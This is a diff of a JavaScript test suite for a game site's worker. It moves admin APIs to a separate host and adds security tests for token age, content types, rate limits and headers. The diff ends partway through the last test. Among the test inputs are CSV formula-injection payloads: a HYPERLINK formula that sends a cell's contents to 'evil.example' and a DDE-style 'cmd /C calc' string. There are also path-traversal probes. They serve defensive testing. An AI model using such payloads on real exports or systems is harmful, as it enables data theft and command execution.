@@ -10,16 +10,19 @@ import { makeEnv, fakeCredential, google } from '../devserver.mjs';
 
 const ROOT = path.join(path.dirname(fileURLToPath(import.meta.url)), '../public');
 const ORIGIN = 'http://localhost:8788';
-const newEnv = (vars = {}) => makeEnv(ROOT, { SAVE_GAP_MS: '0', ...vars });
+// 管理功能在另一個主機上、用另一個用戶端 ID（見 worker.js「管理主機」）。call() 遇到 /api/admin/* 會自動改打管理主機；要指定主機用 { at: 來源 }。
+const ADMIN_ORIGIN = 'http://admin.localhost:8788', ADMIN_VARS = { ADMIN_HOST: 'admin.localhost', ADMIN_CLIENT_ID: 'admin-client', SITE_ORIGIN: ORIGIN };
+const newEnv = (vars = {}) => makeEnv(ROOT, { SAVE_GAP_MS: '0', ...ADMIN_VARS, ...vars });
+const adminCred = (claims = {}, header = {}) => fakeCredential({ aud: 'admin-client', iat: Math.floor(Date.now() / 1000), ...claims }, header);
 
-async function call(env, method, p, { body, cookie, bearer, headers = {}, raw } = {}) {
-  const h = { ...headers };
-  if (method === 'POST' && !('origin' in h)) h.origin = ORIGIN;
+async function call(env, method, p, { body, cookie, bearer, headers = {}, raw, at } = {}) {
+  const h = { ...headers }, base = at || (p.startsWith('/api/admin/') ? ADMIN_ORIGIN : ORIGIN);
+  if (method === 'POST' && !('origin' in h)) h.origin = base;
   if (method === 'POST' && !('content-type' in h)) h['content-type'] = 'application/json';
   for (const k of Object.keys(h)) if (h[k] === null) delete h[k];
   if (cookie) h.cookie = cookie;
   if (bearer) h.authorization = 'Bearer ' + bearer;
-  const rq = new Request(ORIGIN + p, { method, headers: h, body: method === 'POST' ? (raw !== undefined ? raw : JSON.stringify(body || {})) : undefined });
+  const rq = new Request(base + p, { method, headers: h, body: method === 'POST' ? (raw !== undefined ? raw : JSON.stringify(body || {})) : undefined });
   Object.defineProperty(rq, 'cf', { value: { country: 'TW', city: 'Taipei' } });
   const res = await worker.fetch(rq, env);
   const text = Buffer.from(await res.arrayBuffer()).toString('utf8');   // 保留 BOM
@@ -385,27 +388,27 @@ T('管理：只有 cookie 一律 401（就算是管理者的 cookie）；非管�
     assert.equal((await call(env, 'GET', p)).status, 401, p + ' 未登入');
     assert.equal((await call(env, 'GET', p, { cookie: player.cookie })).status, 401, p + ' 玩家 cookie');
     assert.equal((await call(env, 'GET', p, { cookie: bossSession.cookie })).status, 401, p + ' 管理者的 cookie 也不行');
-    assert.equal((await call(env, 'GET', p, { bearer: await fakeCredential(amy) })).status, 403, p + ' 非管理者 token');
-    assert.equal((await call(env, 'GET', p, { cookie: bossSession.cookie, bearer: await fakeCredential(amy) })).status, 403);
-    assert.equal((await call(env, 'GET', p, { bearer: await fakeCredential({ ...boss, aud: 'other' }) })).status, 401, p + ' 別的用戶端的 token');
-    assert.equal((await call(env, 'GET', p, { bearer: await fakeCredential({ ...boss, exp: 1 }) })).status, 401, p + ' 過期 token');
+    assert.equal((await call(env, 'GET', p, { bearer: await adminCred(amy) })).status, 403, p + ' 非管理者 token');
+    assert.equal((await call(env, 'GET', p, { cookie: bossSession.cookie, bearer: await adminCred(amy) })).status, 403);
+    assert.equal((await call(env, 'GET', p, { bearer: await adminCred({ ...boss, aud: 'other' }) })).status, 401, p + ' 別的用戶端的 token');
+    assert.equal((await call(env, 'GET', p, { bearer: await adminCred({ ...boss, exp: 1 }) })).status, 401, p + ' 過期 token');
     assert.equal((await call(env, 'GET', p, { bearer: 'a.b.c' })).status, 401);
   }
   assert.equal((await call(env, 'POST', '/api/admin/remove', { cookie: bossSession.cookie, body: { id: '111' } })).status, 401);
-  assert.equal((await call(env, 'POST', '/api/admin/remove', { bearer: await fakeCredential(amy), body: { id: '999' } })).status, 403);
+  assert.equal((await call(env, 'POST', '/api/admin/remove', { bearer: await adminCred(amy), body: { id: '999' } })).status, 403);
   assert.equal(one(env, 'SELECT COUNT(*) n FROM users').n, 2);
   assert.equal((await call(env, 'GET', '/api/me', { cookie: bossSession.cookie })).data.admin, undefined);
-  const tok = await fakeCredential(boss);
+  const tok = await adminCred(boss);
   const r = await call(env, 'GET', '/api/admin/users', { bearer: tok });
   assert.equal(r.status, 200); assert.equal(r.data.users.length, 2); assert.deepEqual(r.data.games.map((g) => g.slug), JSON.parse((await import('node:fs')).readFileSync(new URL('../public/games.json', import.meta.url), 'utf8')).map((g) => g.slug));
   assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: tok })).status, 200, '同一張 token 在有效期內可以重複用於管理頁');
   assert.equal(JSON.stringify(r.data).includes('unsub'), false);
   // 信箱大小寫、多個管理者
   const env2 = newEnv({ ADMIN_EMAILS: ' Boss@Example.com , second@example.com ' });
-  assert.equal((await call(env2, 'GET', '/api/admin/users', { bearer: await fakeCredential(boss) })).status, 200);
-  assert.equal((await call(env2, 'GET', '/api/admin/users', { bearer: await fakeCredential({ sub: '5', email: 'second@example.com' }) })).status, 200);
+  assert.equal((await call(env2, 'GET', '/api/admin/users', { bearer: await adminCred(boss) })).status, 200);
+  assert.equal((await call(env2, 'GET', '/api/admin/users', { bearer: await adminCred({ sub: '5', email: 'second@example.com' }) })).status, 200);
   const env3 = newEnv({ ADMIN_EMAILS: '' });
-  assert.equal((await call(env3, 'GET', '/api/admin/users', { bearer: await fakeCredential(boss) })).status, 403);
+  assert.equal((await call(env3, 'GET', '/api/admin/users', { bearer: await adminCred(boss) })).status, 404, '沒有設定管理者信箱：管理功能整個關閉');
   // 移除帳號
   await save(env, player.cookie, 'duvet', { base: 0, data: { a: 1 }, score: 42 });
   const rm = await call(env, 'POST', '/api/admin/remove', { bearer: tok, body: { id: '111' } });
@@ -415,7 +418,7 @@ T('管理：只有 cookie 一律 401（就算是管理者的 cookie）；非管�
 
 T('管理匯出：三份 CSV 的人剛好對；公式開頭的儲存格被加上單引號；每次匯出留紀錄', async () => {
   const env = newEnv();
-  const tok = await fakeCredential({ sub: '999', email: 'boss@example.com' });
+  const tok = await adminCred({ sub: '999', email: 'boss@example.com' });
   const people = [
     [{ sub: 'e1', email: 'explicit1@example.com', given_name: '=HYPERLINK("https://evil.example/?"&B2,"點我")' }, true],
     [{ sub: 'e2', email: '+1@evil.example', given_name: '@SUM(1+1)*cmd|\' /C calc\'!A0' }, true],
@@ -510,7 +513,7 @@ T('自動插入 account.js：只有 games.json 裡的遊戲頁會被插入、只
   assert.equal((await get('/g-missing')).status, 404, '清單裡有、但檔案不存在：照原樣回 404');
   // 首頁、管理頁、隱私頁、下載頁：只插 account.js 一支（圓形帳號按鈕每一頁都有），沒有 data-game、沒有 nav.js／sound.js／start.js；其餘內容不變；ETag 是我們自己的
   put('downloads/index.html', page('downloads')); put('home2/index.html', page('x'));
-  for (const p of ['/', '/admin', '/privacy', '/downloads']) {
+  for (const p of ['/', '/privacy', '/downloads']) {
     r = await get(p); const own = fs.readFileSync(path.join(root, p === '/' ? 'index.html' : p.slice(1) + '/index.html'), 'utf8');
     assert.equal(r.status, 200, p); assert.equal(count(r.text), 1, p + '：插一次'); assert.ok(r.text.includes('<head>\n<script src="/account.js"></script>\n<meta charset="utf-8">'), p + '：緊接在 <head> 後面');
     assert.equal(r.text.replace('\n<script src="/account.js"></script>', ''), own, p + '：其餘內容一個字都沒變'); assert.equal(/data-auto|data-game|\/(nav|sound|start)\.js/.test(r.text), false, p + '：只有 account.js');
@@ -520,7 +523,7 @@ T('自動插入 account.js：只有 games.json 裡的遊戲頁會被插入、只
     assert.equal((await get(p, { 'if-none-match': 'W/' + r.h.get('etag') + ', "x"' })).status, 304, p + '：If-None-Match 是一串、帶 W/ 也認得'); assert.equal((await get(p, { 'if-none-match': '"something-else"' })).status, 200);
     assert.equal(count((await get(p)).text), 1);
   }
-  assert.match((await get('/admin')).h.get('content-security-policy'), /^default-src 'none'/, '管理頁還是比較嚴的那一份 CSP'); assert.equal((await get('/admin')).h.get('cache-control'), 'no-store');
+  assert.equal((await get('/admin')).status, 404, '遊戲主機上沒有管理頁（管理頁只在 ADMIN_HOST 上，見下面「管理主機」那一組）');
   assert.equal(await serveWithAccount(new Request(ORIGIN + '/', { method: 'POST' }), env), null);
   // 頁面自己已經接了 account.js（線上的首頁最下面有那一行）：原樣送出，不重複；304 照樣會回
   const ownHome = page('home <script src="/account.js"></script>'); put('index.html', ownHome);
@@ -540,6 +543,11 @@ T('自動插入 account.js：只有 games.json 裡的遊戲頁會被插入、只
   const rule = fs.readFileSync(path.join(ROOT, '_headers'), 'utf8').split('\n').find((l, i, a) => a.slice(0, i).some((x) => x.trim() === '/*') && /^\s+Content-Security-Policy:/.test(l)).replace(/^\s+Content-Security-Policy:\s*/, '').trim();
   assert.equal(b.headers.get('content-security-policy'), rule, 'worker 裡的備用 CSP 要和 public/_headers 的 /* 規則一字不差');
   assert.equal(b.headers.get('x-content-type-options'), 'nosniff'); assert.equal(b.headers.get('referrer-policy'), 'strict-origin-when-cross-origin');
+  // 首頁、隱私頁、下載頁也一樣會補（以前只有遊戲頁會補，這幾頁在 _headers 沒套用時完全沒有 CSP）
+  for (const p of ['/', '/privacy', '/downloads']) { const x = await worker.fetch(new Request(ORIGIN + p), bare); assert.equal(x.headers.get('content-security-policy'), rule, p + '：備用 CSP'); assert.equal(x.headers.get('x-content-type-options'), 'nosniff'); assert.equal(x.headers.get('strict-transport-security'), 'max-age=31536000'); assert.equal(x.headers.get('x-frame-options'), 'DENY'); }
+  // _headers 的 /* 規則和 worker 的備用標頭是同一組（HSTS、X-Frame-Options 也是）
+  const withRules = await worker.fetch(new Request(ORIGIN + '/g-plain'), env);
+  for (const k of ['strict-transport-security', 'x-frame-options', 'x-content-type-options', 'referrer-policy']) assert.equal(withRules.headers.get(k), b.headers.get(k), k + '：_headers 和備用的要一樣');
   fs.rmSync(root, { recursive: true, force: true }); resetGameListCache();
 });
 
@@ -685,7 +693,7 @@ T('驗證順序：aud 不對、過期、沒驗證信箱的憑證在連網抓公�
 });
 
 T('管理：GET /api/admin/users 不寫資料庫；名額計數對不上時用 POST /api/admin/recount 校正', async () => {
-  const env = newEnv(); const tok = await fakeCredential({ sub: '999', email: 'boss@example.com' });
+  const env = newEnv(); const tok = await adminCred({ sub: '999', email: 'boss@example.com' });
   await signIn(env, amy); await signIn(env, { sub: '222', email: 'bo@example.com' });
   env.DB.raw.exec("UPDATE meta SET v = 7 WHERE k = 'users'");
   const seen = []; const prep = env.DB.prepare; env.DB.prepare = (x) => { seen.push(x); return prep(x); };
@@ -694,12 +702,12 @@ T('管理：GET /api/admin/users 不寫資料庫；名額計數對不上時用 P
   assert.equal(seen.filter((x) => /^\s*(INSERT|UPDATE|DELETE)/i.test(x)).length, 0, 'GET 沒有任何寫入'); assert.equal(one(env, "SELECT v FROM meta WHERE k='users'").v, 7);
   env.DB.prepare = prep;
   assert.equal((await call(env, 'POST', '/api/admin/recount', { cookie: 'x=1' })).status, 401);
-  assert.equal((await call(env, 'POST', '/api/admin/recount', { bearer: await fakeCredential(amy) })).status, 403);
+  assert.equal((await call(env, 'POST', '/api/admin/recount', { bearer: await adminCred(amy) })).status, 403);
   const fix = await call(env, 'POST', '/api/admin/recount', { bearer: tok }); assert.equal(fix.data.users, 2); assert.equal(one(env, "SELECT v FROM meta WHERE k='users'").v, 2);
 });
 
 T('MARKETING_MODE：預設 notice；optin 模式新帳號是 none、只有勾選的人進名單', async () => {
-  const tok = await fakeCredential({ sub: '999', email: 'boss@example.com' });
+  const tok = await adminCred({ sub: '999', email: 'boss@example.com' });
   const def = newEnv(); assert.equal((await call(def, 'GET', '/api/me')).data.marketingMode, 'notice'); assert.equal((await call(def, 'GET', '/api/status')).data.marketingMode, 'notice'); assert.equal((await call(def, 'GET', '/api/me')).data.ageGate, false);
   const env = newEnv({ MARKETING_MODE: 'optin' });
   assert.equal((await call(env, 'GET', '/api/me')).data.marketingMode, 'optin');
@@ -724,7 +732,7 @@ T('MARKETING_MODE：預設 notice；optin 模式新帳號是 none、只有勾選
 });
 
 T('AGE_GATE：關閉（預設）時不收也不存年齡；打開時 13–17 歲不能被開啟通知、不能領禮物、不進任何名單', async () => {
-  const tok = await fakeCredential({ sub: '999', email: 'boss@example.com' });
+  const tok = await adminCred({ sub: '999', email: 'boss@example.com' });
   const off = newEnv();
   const o = await signIn(off, amy, { ageBand: 'teen', marketing: true });   // 關閉時送了也沒用
   assert.equal(o.me.user.teen, false); assert.equal(o.me.user.marketing, 'explicit'); assert.equal(one(off, 'SELECT teen FROM users').teen, 0);
@@ -754,6 +762,169 @@ T('AGE_GATE：關閉（預設）時不收也不存年齡；打開時 13–17 歲
   assert.equal((await call(env, 'GET', '/api/admin/export?list=explicit', { bearer: tok })).text.includes('ad1@'), false);
   assert.match((await call(env, 'GET', '/api/admin/export?list=all', { bearer: tok })).text, /13–17 歲/);
   assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: tok })).data.users.find((u) => u.email === 'teen1@example.com').teen, true);
+});
+
+/* ================= 安全檢查（2027-01）加的測試 ================= */
+const boss0 = { sub: '999', email: 'boss@example.com', given_name: '老闆' };
+const nowSec = () => Math.floor(Date.now() / 1000);
+
+T('管理主機：玩家登入的憑證不能當管理憑證；管理憑證在遊戲主機上沒用；設定少一項就整個關閉', async () => {
+  const env = newEnv(); await signIn(env, amy);
+  // 1. 發給玩家登入用戶端（aud = GOOGLE_CLIENT_ID）的憑證，就算是管理者本人的，也不能用在管理 API
+  const playerTok = await fakeCredential({ ...boss0, iat: nowSec() });
+  assert.equal((await call(env, 'POST', '/api/login', { body: { credential: playerTok } })).status, 200, '這張憑證本身是有效的玩家登入憑證');
+  for (const p of ['/api/admin/users', '/api/admin/export?list=all']) assert.equal((await call(env, 'GET', p, { bearer: playerTok })).status, 401, p + '：玩家憑證在管理主機上 401');
+  assert.equal((await call(env, 'POST', '/api/admin/remove', { bearer: playerTok, body: { id: '111' } })).status, 401);
+  assert.equal((await call(env, 'POST', '/api/admin/remove', { bearer: await fakeCredential({ ...boss0, iat: nowSec() }), body: { id: '111' } })).status, 401);
+  // 2. 真的管理憑證，打到遊戲主機：404（那裡根本沒有管理 API），資料沒動
+  const tok = await adminCred(boss0);
+  for (const p of ['/api/admin/users', '/api/admin/export?list=all', '/api/admin/config', '/api/admin/', '/api/admin', '/api/Admin/users', '/api/%61dmin/users', '/api//admin/users']) {
+    const r = await call(env, 'GET', p, { bearer: tok, at: ORIGIN }); assert.equal(r.status, 404, p + '：遊戲主機上 404'); assert.equal(/amy@/.test(r.text), false);
+  }
+  assert.equal((await call(env, 'POST', '/api/admin/remove', { bearer: tok, body: { id: '111' }, at: ORIGIN })).status, 404);
+  assert.equal((await call(env, 'POST', '/api/admin/recount', { bearer: tok, at: ORIGIN })).status, 404);
+  assert.equal(one(env, 'SELECT COUNT(*) n FROM users').n, 2);
+  for (const p of ['/admin', '/admin/', '/admin/index.html', '/admin/admin.js', '/Admin', '/%61dmin', '//admin', '/admin/%2e%2e/admin']) assert.equal((await worker.fetch(new Request(ORIGIN + p), env)).status, 404, p + '：遊戲主機上沒有管理頁');
+  // 3. 管理主機上才行
+  const ok = await call(env, 'GET', '/api/admin/users', { bearer: tok }); assert.equal(ok.status, 200); assert.equal(ok.data.users.length, 2);
+  // 4. 設定少任何一項（或管理用的用戶端 ID 和玩家的一樣）＝關閉：管理主機上也是 404，玩家那邊照常
+  for (const vars of [{ ADMIN_HOST: '' }, { ADMIN_CLIENT_ID: '' }, { ADMIN_EMAILS: '' }, { ADMIN_CLIENT_ID: 'test-client' }, { ADMIN_HOST: 'https://admin.localhost' }, { ADMIN_HOST: undefined, ADMIN_CLIENT_ID: undefined }]) {
+    const off = newEnv(vars); await signIn(off, amy);
+    for (const t of [await adminCred(boss0), await fakeCredential({ ...boss0, iat: nowSec() })]) for (const at of [ORIGIN, ADMIN_ORIGIN]) {
+      assert.equal((await call(off, 'GET', '/api/admin/users', { bearer: t, at })).status, 404, JSON.stringify(vars) + ' ' + at);
+      assert.equal((await call(off, 'POST', '/api/admin/remove', { bearer: t, body: { id: '111' }, at })).status, 404);
+    }
+    assert.equal((await call(off, 'GET', '/api/admin/config')).status, 404);
+    assert.equal((await worker.fetch(new Request(ADMIN_ORIGIN + '/admin'), off)).status, 404); assert.equal((await worker.fetch(new Request(ORIGIN + '/admin'), off)).status, 404);
+    assert.equal(one(off, 'SELECT COUNT(*) n FROM users').n, 1); assert.equal((await call(off, 'GET', '/api/status')).status, 200);
+  }
+});
+
+T('管理主機：憑證要是 10 分鐘內簽發的；沒有 iat、太舊、來源不對都不收', async () => {
+  const env = newEnv(); await signIn(env, amy);
+  assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: await adminCred(boss0, {}) })).status, 200);
+  assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: await adminCred({ ...boss0, iat: nowSec() - 590 }) })).status, 200);
+  const stale = await call(env, 'GET', '/api/admin/users', { bearer: await adminCred({ ...boss0, iat: nowSec() - 601 }) });
+  assert.equal(stale.status, 401); assert.equal(stale.data.error, 'stale_credential');
+  assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: await fakeCredential({ ...boss0, aud: 'admin-client' }) })).status, 401, '沒有 iat');
+  assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: await adminCred({ ...boss0, iat: String(nowSec()) }) })).status, 401, 'iat 不是數字');
+  assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: await adminCred({ ...boss0, iat: nowSec() + 3600 }) })).status, 401, 'iat 在未來');
+  // 同一張憑證：剛簽發時可以用，10 分鐘後同一張就不行了（被拿走的憑證最多用 10 分鐘）
+  const tok = await adminCred(boss0), realNow = Date.now;
+  assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: tok })).status, 200);
+  try { Date.now = () => realNow() + 10 * 60 * 1000 + 2000; assert.equal((await call(env, 'GET', '/api/admin/users', { bearer: tok })).status, 401); } finally { Date.now = realNow; }
+  // POST 還是要同源：從遊戲主機的頁面打過來（Origin 不同）403
+  assert.equal((await call(env, 'POST', '/api/admin/remove', { bearer: tok, body: { id: '111' }, headers: { origin: ORIGIN } })).status, 403);
+  assert.equal((await call(env, 'POST', '/api/admin/remove', { bearer: tok, body: { id: '111' }, headers: { origin: 'https://evil.example' } })).status, 403);
+  assert.equal(one(env, 'SELECT COUNT(*) n FROM users').n, 1);
+});
+
+T('管理主機：只有管理頁和 /api/admin/*，其他一律 404；標頭由 worker 自己設（嚴格 CSP、no-store），不靠 _headers', async () => {
+  const env = newEnv(); await signIn(env, amy, { marketing: true });
+  const t = one(env, 'SELECT unsub_token FROM users').unsub_token;
+  const get = (p, e = env, init = {}) => worker.fetch(new Request(ADMIN_ORIGIN + p, init), e);
+  // 沒有遊戲頁、沒有首頁、沒有玩家的 API、沒有共用程式
+  for (const p of ['/duvet', '/duvet-coin', '/privacy', '/index.html', '/account.js', '/nav.js', '/games.json', '/icons/duvet.svg', '/sound-test.html', '/admin/other.js', '/admin/index.html/', '/ws/room1',
+    '/api/me', '/api/status', '/api/me/export', '/api/save/duvet', '/api/unsub?t=' + t, '/api/nope']) {
+    const r = await get(p); assert.equal(r.status, 404, p + '：管理主機上 404'); assert.equal(r.headers.get('cache-control'), 'no-store', p);
+  }
+  for (const p of ['/api/login', '/api/logout', '/api/save/duvet', '/api/marketing', '/api/delete', '/api/unsub?t=' + t]) assert.equal((await call(env, 'POST', p, { at: ADMIN_ORIGIN, body: { credential: await fakeCredential(boss0) } })).status, 404, 'POST ' + p);
+  assert.equal(one(env, 'SELECT marketing FROM users').marketing, 'explicit', '管理主機上的取消連結沒有作用（那是遊樂場主機的事）');
+  assert.equal((await get('/admin', env, { method: 'POST' })).status, 404);
+  const home = await get('/'); assert.equal(home.status, 302); assert.equal(home.headers.get('location'), '/admin');
+  // 管理頁：內容就是 public/admin/index.html，沒有被插入 account.js；標頭是 worker 自己的
+  const hdr = fs.readFileSync(path.join(ROOT, '_headers'), 'utf8');
+  const adminRule = hdr.slice(hdr.indexOf('\n/admin\n')).split('\n').find((l) => /^\s+Content-Security-Policy:/.test(l)).replace(/^\s+Content-Security-Policy:\s*/, '').trim();
+  const noRules = fs.mkdtempSync(path.join(os.tmpdir(), 'sa-admin-')); fs.cpSync(ROOT, noRules, { recursive: true }); fs.rmSync(path.join(noRules, '_headers'));
+  for (const e of [env, makeEnv(noRules, ADMIN_VARS)]) for (const p of ['/admin', '/admin/', '/admin/admin.js']) {
+    const r = await get(p, e), text = await r.text(); assert.equal(r.status, 200, p);
+    assert.equal(text, fs.readFileSync(path.join(ROOT, p === '/admin/admin.js' ? 'admin/admin.js' : 'admin/index.html'), 'utf8'), p + '：原樣送出');
+    assert.equal(r.headers.get('content-security-policy'), adminRule, p + '：CSP 和 _headers 的 /admin 規則一字不差（不論 _headers 有沒有套用）');
+    assert.equal(r.headers.get('content-security-policy').includes("'unsafe-inline' https://accounts"), false); assert.equal(/script-src[^;]*unsafe-inline|jsdelivr|cloudflareinsights/.test(r.headers.get('content-security-policy')), false);
+    assert.equal(r.headers.get('cache-control'), 'no-store'); assert.equal(r.headers.get('x-content-type-options'), 'nosniff'); assert.equal(r.headers.get('x-frame-options'), 'DENY');
+    assert.equal(r.headers.get('referrer-policy'), 'no-referrer'); assert.match(r.headers.get('x-robots-tag'), /noindex/); assert.equal(r.headers.get('strict-transport-security'), 'max-age=31536000');
+    assert.match(r.headers.get('content-type'), p.endsWith('.js') ? /javascript/ : /text\/html/); assert.equal(r.headers.get('etag'), null);
+  }
+  fs.rmSync(noRules, { recursive: true, force: true });
+  const page = fs.readFileSync(path.join(ROOT, 'admin/index.html'), 'utf8'), js = fs.readFileSync(path.join(ROOT, 'admin/admin.js'), 'utf8').replace(/\/\*[\s\S]*?\*\//g, '').replace(/(^|\s)\/\/[^\n]*/g, '$1');   // 註解不算
+  assert.equal(/account\.js|data-sa-slot/.test(page), false, '管理頁不載入遊樂場的 account.js'); assert.equal(/<script(?![^>]*\ssrc=)/.test(page), false, '管理頁沒有寫在頁面裡的 script');
+  assert.equal(/googleusercontent\.com|\/api\/status|\/api\/me|localStorage|sessionStorage|document\.cookie/.test(js), false, 'admin.js：不寫死用戶端 ID、不用玩家的 API、憑證不落地');
+  // 用戶端 ID 由管理主機告訴頁面：是管理專用的那一個，不是玩家登入的
+  const cfg = await call(env, 'GET', '/api/admin/config'); assert.equal(cfg.status, 200); assert.equal(cfg.data.clientId, 'admin-client'); assert.equal(cfg.data.maxAgeSec, 600);
+  assert.equal(cfg.headers.get('cache-control'), 'no-store'); assert.equal(cfg.headers.get('content-security-policy'), adminRule); assert.equal(cfg.headers.get('access-control-allow-origin'), null);
+  assert.equal((await call(env, 'GET', '/api/status')).data.clientId, 'test-client', '遊戲主機給的是玩家登入的用戶端 ID'); assert.equal(JSON.stringify((await call(env, 'GET', '/api/status')).data).includes('admin-client'), false);
+  // 名單裡的取消連結指向遊樂場（SITE_ORIGIN），不是管理主機
+  const csv = (await call(env, 'GET', '/api/admin/export?list=explicit', { bearer: await adminCred(boss0) })).text;
+  assert.ok(csv.includes(ORIGIN + '/api/unsub?t=' + t)); assert.equal(csv.includes('admin.localhost'), false);
+  const prod = newEnv({ SITE_ORIGIN: '' }); await signIn(prod, amy, { marketing: true });
+  assert.ok((await call(prod, 'GET', '/api/admin/export?list=explicit', { bearer: await adminCred(boss0) })).text.includes('https://play.suising.com/api/unsub?t='));
+  // 壞掉的請求也不會漏出錯誤細節
+  const broken = newEnv(); broken.DB.prepare = () => { throw new Error('D1_ERROR: near "SELECT": secret detail'); };
+  const lg = console.error; console.error = () => {};
+  try { const r = await call(broken, 'GET', '/api/admin/users', { bearer: await adminCred(boss0) }); assert.equal(r.status, 500); assert.equal(/D1_ERROR|secret|SELECT|stack/i.test(r.text), false); assert.equal(r.headers.get('cache-control'), 'no-store'); } finally { console.error = lg; }
+});
+
+T('登入憑證：nbf／iat 在未來的不收（容許 5 分鐘）、exp 要是數字', async () => {
+  const env = newEnv(); const n = nowSec();
+  const login = async (claims) => (await call(env, 'POST', '/api/login', { body: { credential: await fakeCredential({ ...amy, ...claims }) } })).status;
+  assert.equal(await login({ nbf: n + 3600 }), 401, 'nbf 一小時後才生效'); assert.equal(await login({ iat: n + 3600 }), 401, 'iat 在一小時後');
+  assert.equal(await login({ exp: String(n + 600) }), 401, 'exp 是字串'); assert.equal(await login({ nbf: 'soon' }), 401); assert.equal(await login({ sub: 111 }), 401, 'sub 不是字串'); assert.equal(await login({ email: ['amy@example.com'] }), 401);
+  assert.equal(one(env, 'SELECT COUNT(*) n FROM users').n, 0);
+  assert.equal(await login({ nbf: n + 200, iat: n + 200 }), 200, '時鐘差 5 分鐘以內可以'); assert.equal(await login({ nbf: n - 30, iat: n - 30 }), 200); assert.equal(await login({}), 200, '沒有 nbf／iat 的照舊');
+});
+
+T('POST 只收 application/json：text/plain; x=application/json 這種不用預檢的型別 415', async () => {
+  const env = newEnv();
+  for (const ct of ['text/plain; x=application/json', 'text/plain;application/json', 'application/x-www-form-urlencoded; application/json', 'multipart/form-data; boundary=application/json', 'application/jsonp', 'xapplication/json', '']) {
+    assert.equal((await call(env, 'POST', '/api/login', { headers: { 'content-type': ct || null }, body: { credential: await fakeCredential(amy) } })).status, 415, JSON.stringify(ct));
+  }
+  assert.equal(one(env, 'SELECT COUNT(*) n FROM users').n, 0);
+  for (const ct of ['application/json', 'application/json; charset=utf-8', 'Application/JSON;charset=UTF-8', ' application/json ']) assert.equal((await call(env, 'POST', '/api/login', { headers: { 'content-type': ct }, body: { credential: await fakeCredential(amy) } })).status, 200, ct);
+});
+
+T('還原上一份也算進每日寫入上限（以前可以無限次寫資料庫）', async () => {
+  const env = newEnv(); const { cookie } = await signIn(env, amy);
+  await save(env, cookie, 'duvet', { base: 0, data: { a: 1 } }); await save(env, cookie, 'duvet', { base: 1, force: true, data: { a: 2 } });
+  const restore = () => call(env, 'POST', '/api/save/duvet/restore', { cookie });
+  const r1 = await restore(); assert.equal(r1.status, 200); assert.deepEqual(r1.data.save.data, { a: 1 }); assert.equal(one(env, 'SELECT day_n FROM saves').day_n, 3, '還原有算一次');
+  rateLimitDebug().clear(); env.DB.raw.exec('UPDATE saves SET day_n = 999');
+  assert.equal((await restore()).status, 200); assert.equal(one(env, 'SELECT day_n FROM saves').day_n, 1000);
+  const rev = one(env, 'SELECT rev FROM saves').rev;
+  for (let i = 0; i < 5; i++) { const r = await restore(); assert.equal(r.status, 429); assert.equal(r.data.error, 'daily_limit'); assert.ok(r.data.retryAfter > 0); }
+  assert.equal(one(env, 'SELECT rev FROM saves').rev, rev, '超過上限：資料庫沒有再被寫');
+  assert.equal((await save(env, cookie, 'duvet', { base: rev, data: { a: 3 } })).status, 429, '存檔和還原共用同一個上限');
+  env.DB.raw.exec('UPDATE saves SET day = day - 1'); assert.equal((await restore()).status, 200, '隔天恢復'); assert.equal(one(env, 'SELECT day_n FROM saves').day_n, 1);
+  assert.equal((await call(env, 'POST', '/api/save/d-sort/restore', { cookie })).status, 404, '沒有上一份：照舊 404');
+});
+
+T('行銷狀態 24 小時內最多改 20 次（同意紀錄不會無限長）；關閉永遠可以', async () => {
+  const env = newEnv(); const { cookie } = await signIn(env, amy);
+  const set = (state) => call(env, 'POST', '/api/marketing', { cookie, body: { state, ver: '4' } });
+  let ok = 0, limited = 0;
+  for (let i = 0; i < 60; i++) { rateLimitDebug().clear(); const r = await set(i % 2 ? 'off' : 'explicit'); if (r.status === 200) ok++; else { assert.equal(r.status, 429); assert.equal(r.data.error, 'too_many_changes'); limited++; } }
+  const rows = one(env, 'SELECT COUNT(*) n FROM consent_log').n;
+  assert.ok(rows <= 22, '同意紀錄停在上限附近：' + rows); assert.ok(limited >= 19, '超過之後被擋：' + limited);
+  await set('off'); assert.equal(one(env, 'SELECT marketing FROM users').marketing, 'off', '「關閉」不會被擋');
+  assert.equal((await set('explicit')).status, 429); assert.equal(one(env, 'SELECT marketing FROM users').marketing, 'off');
+  env.DB.raw.exec('UPDATE consent_log SET at = at - 90000000'); assert.equal((await set('explicit')).status, 200, '過了一天可以再改'); assert.equal(one(env, 'SELECT marketing FROM users').marketing, 'explicit');
+});
+
+T('登出：登入狀態已經失效也會把 cookie 清掉；其他 /api/* 和 POST 也有流量上限', async () => {
+  const env = newEnv(); const dbg = rateLimitDebug(); dbg.clear();
+  const a = await signIn(env, amy); await call(env, 'POST', '/api/logout', { cookie: a.cookie });
+  const again = await call(env, 'POST', '/api/logout', { cookie: a.cookie });
+  assert.equal(again.status, 200); assert.match(again.setCookie, /^__Host-sp_session=x; Path=\/; Max-Age=0; HttpOnly; Secure; SameSite=Lax$/);
+  assert.equal((await call(env, 'POST', '/api/logout', { cookie: '__Host-sp_session=' + 'ab'.repeat(32) })).status, 200); assert.equal((await call(env, 'POST', '/api/logout', { headers: { origin: 'https://evil.example' } })).status, 403);
+  assert.equal((await call(env, 'POST', '/api/delete', { cookie: a.cookie })).status, 401, '其他動作照舊 401');
+  // 每個 IP：亂帶 cookie 打 /api/save/*（每次都要查一次資料庫）最多 600 次／分
+  dbg.clear(); const ip = { 'cf-connecting-ip': '203.0.113.9' }; let st = 0, n = 0;
+  for (let i = 0; i < 640; i++) { st = (await call(env, 'GET', '/api/save/duvet', { headers: ip, cookie: '__Host-sp_session=' + String(i).padStart(64, '0') })).status; if (st === 401) n++; }
+  assert.equal(n, 600); assert.equal(st, 429);
+  assert.equal((await call(env, 'GET', '/api/save/duvet', { headers: { 'cf-connecting-ip': '203.0.113.10' } })).status, 401, '別的 IP 不受影響');
+  // 每個登入狀態：每分鐘最多 90 次 POST
+  dbg.clear(); const b = await signIn(env, amy); n = 0;
+  for (let i = 0; i < 100; i++) { const r = await call(env, 'POST', '/api/reward/duvet', { cookie: b.cookie }); if (r.status === 429 && r.data.error === 'rate_limited') n++; }
